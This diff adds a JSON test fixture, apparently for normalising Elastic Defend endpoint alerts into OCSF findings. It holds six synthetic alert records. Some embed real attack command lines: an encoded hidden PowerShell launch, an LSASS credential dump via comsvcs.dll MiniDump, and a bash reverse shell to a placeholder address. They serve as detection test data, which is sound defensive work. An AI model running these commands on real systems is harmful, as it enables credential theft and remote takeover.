@@ -1,0 +1,22 @@
+{
+  "id": "elastic_defend_endpoint_json",
+  "category": "endpoint_edr_cwpp_ebpf_vuln",
+  "vendor": "Elastic Defend Endpoint",
+  "description": "Enterprise endpoint edr cwpp ebpf vuln telemetry (JSON) for Elastic Defend Endpoint [wave3]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    2004
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "finding_info.title"
+  ],
+  "samples": [
+    "{\"@timestamp\":\"2026-11-28T14:22:01.112Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"endpoint\",\"version\":\"8.15.2\"},\"event\":{\"kind\":\"alert\",\"category\":[\"malware\",\"process\"],\"action\":\"prevented\",\"outcome\":\"success\",\"severity\":99},\"host\":{\"name\":\"wkstn-alice.corp.example.com\",\"ip\":[\"10.20.1.15\"],\"os\":{\"platform\":\"windows\"}},\"user\":{\"name\":\"alice\",\"domain\":\"CORP\"},\"process\":{\"pid\":6412,\"name\":\"powershell.exe\",\"command_line\":\"powershell.exe -NoP -W Hidden -Enc SQBFAFgA\",\"parent\":{\"name\":\"WINWORD.EXE\",\"pid\":4120}},\"rule\":{\"name\":\"Malicious Behavior Detection: Office Spawned PowerShell\"},\"threat\":{\"tactic\":{\"name\":[\"Execution\"]},\"technique\":{\"id\":[\"T1059.001\"]}}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:05.224Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"endpoint\",\"version\":\"8.15.2\"},\"event\":{\"kind\":\"alert\",\"category\":[\"malware\",\"file\"],\"action\":\"quarantined\",\"outcome\":\"success\",\"severity\":99},\"host\":{\"name\":\"wkstn-bob.corp.example.com\",\"ip\":[\"10.20.1.16\"],\"os\":{\"platform\":\"windows\"}},\"user\":{\"name\":\"bob\",\"domain\":\"CORP\"},\"file\":{\"name\":\"stage2.exe\",\"path\":\"C:\\\\Users\\\\bob\\\\Downloads\\\\stage2.exe\",\"hash\":{\"sha256\":\"aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa0001\"}},\"rule\":{\"name\":\"Malware Prevention Alert: Windows.Trojan.CobaltStrike\"}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:10.336Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"endpoint\",\"version\":\"8.15.2\"},\"event\":{\"kind\":\"alert\",\"category\":[\"intrusion_detection\",\"process\"],\"action\":\"detected\",\"outcome\":\"success\",\"severity\":73},\"host\":{\"name\":\"wkstn-charlie.corp.example.com\",\"ip\":[\"10.20.1.18\"],\"os\":{\"platform\":\"windows\"}},\"user\":{\"name\":\"charlie\",\"domain\":\"CORP\"},\"process\":{\"pid\":8840,\"name\":\"rundll32.exe\",\"command_line\":\"rundll32.exe comsvcs.dll, MiniDump 612 C:\\\\Temp\\\\lsass.dmp full\"},\"rule\":{\"name\":\"Credential Access via LSASS Memory Dump\"},\"threat\":{\"tactic\":{\"name\":[\"Credential Access\"]},\"technique\":{\"id\":[\"T1003.001\"]}}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:15.448Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"endpoint\",\"version\":\"8.15.2\"},\"event\":{\"kind\":\"alert\",\"category\":[\"malware\",\"process\"],\"action\":\"prevented\",\"outcome\":\"success\",\"severity\":99},\"host\":{\"name\":\"srv-web-01.corp.example.com\",\"ip\":[\"10.20.2.10\"],\"os\":{\"platform\":\"windows\"}},\"user\":{\"name\":\"DefaultAppPool\",\"domain\":\"IIS APPPOOL\"},\"process\":{\"pid\":7742,\"name\":\"cmd.exe\",\"command_line\":\"cmd.exe /c whoami\",\"parent\":{\"name\":\"w3wp.exe\",\"pid\":3120}},\"rule\":{\"name\":\"Ransomware and Webshell Protection: IIS Spawned Shell\"}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:20.560Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"endpoint\",\"version\":\"8.15.2\"},\"event\":{\"kind\":\"alert\",\"category\":[\"process\"],\"action\":\"detected\",\"outcome\":\"success\",\"severity\":73},\"host\":{\"name\":\"srv-app-02.corp.example.com\",\"ip\":[\"10.20.3.12\"],\"os\":{\"platform\":\"linux\"}},\"user\":{\"name\":\"svc_app\"},\"process\":{\"pid\":18244,\"name\":\"bash\",\"command_line\":\"bash -i >& /dev/tcp/203.0.113.199/4444 0>&1\"},\"rule\":{\"name\":\"Linux Reverse Shell Behavior\"}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:25.672Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"endpoint\",\"version\":\"8.15.2\"},\"event\":{\"kind\":\"alert\",\"category\":[\"memory\"],\"action\":\"prevented\",\"outcome\":\"success\",\"severity\":99},\"host\":{\"name\":\"wkstn-dave.corp.example.com\",\"ip\":[\"10.20.1.25\"],\"os\":{\"platform\":\"macos\"}},\"user\":{\"name\":\"dave\"},\"process\":{\"pid\":4912,\"name\":\"osascript\",\"command_line\":\"osascript -e display dialog\"},\"rule\":{\"name\":\"macOS Memory Threat Prevention: Shellcode Injection\"}}"
+  ]
+}
